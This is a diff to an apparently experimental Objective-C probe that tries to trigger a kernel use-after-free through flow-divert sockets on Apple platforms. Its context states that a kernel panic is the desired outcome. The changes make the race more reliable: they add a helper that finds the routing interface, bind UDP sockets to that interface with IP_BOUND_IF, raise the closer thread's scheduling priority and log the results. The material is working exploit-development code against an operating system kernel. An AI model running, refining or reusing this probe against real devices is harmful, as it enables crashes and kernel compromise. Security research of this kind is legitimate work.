@@ -50,6 +50,9 @@
 // Everything is best-effort and logged to probe.log; a panic is the interesting result.
 
 #import <Foundation/Foundation.h>
+#if __has_include(<pthread/qos.h>)
+#include <pthread/qos.h>
+#endif
 #import <pthread.h>
 #import <unistd.h>
 #import <fcntl.h>
@@ -63,6 +66,8 @@
 #import <sys/time.h>
 #import <netinet/in.h>
 #import <arpa/inet.h>
+#import <ifaddrs.h>
+#import <net/if.h>
 #import <poll.h>
 #import <time.h>
 #import "ProbeLog.h"
@@ -86,6 +91,9 @@
 #define SND_FD_SENTINEL   0x0FFFFFFFu
 
 #define SND_SO_FLOW_DIVERT_TOKEN 0x1106
+#ifndef IP_BOUND_IF
+#define IP_BOUND_IF 25
+#endif
 #define SND_TLV_CTL_UNIT         10
 #define SND_TLV_ERROR_CODE       5
 #define SND_TLV_SPACE_AVAILABLE  9
@@ -274,6 +282,68 @@ static int snd_recv_connect(int kfd, uint32_t *out_conn_be, int timeout_ms,
     return 0;
 }
 
+static int g_snd_ifindex = 0;
+static char g_snd_ifname[IFNAMSIZ + 1] = "";
+static int g_snd_boundif_logged = 0;
+
+// Find the interface index the kernel would use to reach dst: connect() a UDP
+// socket to dst (no packets), getsockname() -> local IPv4 -> getifaddrs match.
+static int snd_find_ifindex(struct sockaddr_in *dst, char *name_out, size_t name_cap) {
+    int ifindex = 0;
+    name_out[0] = 0;
+    int tf = socket(AF_INET, SOCK_DGRAM, 0);
+    if (tf >= 0) {
+        if (connect(tf, (struct sockaddr *)dst, sizeof *dst) == 0) {
+            struct sockaddr_in local;
+            socklen_t ll = sizeof local;
+            memset(&local, 0, sizeof local);
+            if (getsockname(tf, (struct sockaddr *)&local, &ll) == 0 && local.sin_addr.s_addr != 0) {
+                struct ifaddrs *ifa = NULL;
+                if (getifaddrs(&ifa) == 0) {
+                    for (struct ifaddrs *p = ifa; p; p = p->ifa_next) {
+                        if (!p->ifa_addr || p->ifa_addr->sa_family != AF_INET) continue;
+                        struct sockaddr_in *sin = (struct sockaddr_in *)(void *)p->ifa_addr;
+                        if (sin->sin_addr.s_addr == local.sin_addr.s_addr) {
+                            unsigned idx = if_nametoindex(p->ifa_name);
+                            if (idx) {
+                                ifindex = (int)idx;
+                                strncpy(name_out, p->ifa_name, name_cap - 1);
+                                name_out[name_cap - 1] = 0;
+                                break;
+                            }
+                        }
+                    }
+                    freeifaddrs(ifa);
+                }
+            }
+        }
+        close(tf);
+    }
+    if (!ifindex) {
+        struct ifaddrs *ifa = NULL;
+        if (getifaddrs(&ifa) == 0) {
+            const char *pref[3] = { "en0", "pdp_ip0", "lo0" };
+            for (int k = 0; k < 3 && !ifindex; k++) {
+                for (struct ifaddrs *p = ifa; p; p = p->ifa_next) {
+                    if ((p->ifa_flags & IFF_UP) == 0) continue;
+                    if (p->ifa_addr && p->ifa_addr->sa_family != AF_INET) continue;
+                    if (strcmp(p->ifa_name, pref[k]) == 0) {
+                        unsigned idx = if_nametoindex(p->ifa_name);
+                        if (idx) {
+                            ifindex = (int)idx;
+                            strncpy(name_out, p->ifa_name, name_cap - 1);
+                            name_out[name_cap - 1] = 0;
+                            break;
+                        }
+                    }
+                }
+            }
+            freeifaddrs(ifa);
+        }
+    }
+    return ifindex;
+}
+
 static int snd_make_udp(struct sockaddr_in *dst, int use_options, int *out_opt_err,
                         int *out_sndbuf_err) {
     int u = socket(AF_INET, SOCK_DGRAM, 0);
@@ -290,6 +360,12 @@ static int snd_make_udp(struct sockaddr_in *dst, int use_options, int *out_opt_e
             if (out_opt_err) *out_opt_err = errno;
         }
     }
+    if (g_snd_ifindex > 0) {
+        int idx = g_snd_ifindex;
+        if (setsockopt(u, IPPROTO_IP, IP_BOUND_IF, &idx, sizeof idx) != 0) {
+            if (out_sndbuf_err && *out_sndbuf_err == 0) *out_sndbuf_err = errno;
+        }
+    }
     struct sockaddr_in any;
     memset(&any, 0, sizeof any);
     any.sin_len = sizeof any;
@@ -297,6 +373,12 @@ static int snd_make_udp(struct sockaddr_in *dst, int use_options, int *out_opt_e
     any.sin_port = 0;
     any.sin_addr.s_addr = htonl(INADDR_ANY);
     (void)bind(u, (struct sockaddr *)&any, sizeof any);
+    if (!g_snd_boundif_logged) {
+        g_snd_boundif_logged = 1;
+        [[ProbeLog shared] log:@"snduaf: mkudp ifindex=%d(%s) ip_options_err=%d sndbuf_or_boundif_err=%d",
+            g_snd_ifindex, g_snd_ifname, out_opt_err ? *out_opt_err : -1,
+            out_sndbuf_err ? *out_sndbuf_err : -1];
+    }
     (void)dst;
     return u;
 }
@@ -370,6 +452,9 @@ static atomic_int g_closer_stop;
 
 static void *snd_closer_thread(void *arg) {
     (void)arg;
+#if defined(__APPLE__)
+    pthread_set_qos_class_self_np(QOS_CLASS_USER_INTERACTIVE, 0);
+#endif
     int seen = 0;
     for (;;) {
         int req;
@@ -457,6 +542,8 @@ void ProbeSndUAF(void) {
         }
         close(tf);
     }
+    g_snd_ifindex = snd_find_ifindex(&dst, g_snd_ifname, sizeof g_snd_ifname);
+    [[ProbeLog shared] log:@"snduaf: route ifindex=%d name=\"%s\"", g_snd_ifindex, g_snd_ifname];
 
     // Stage A: full single-shot capability check with small packet
     snd_single_shot(kfd, kunit, &dst, SND_FD_SENTINEL, "stageA");
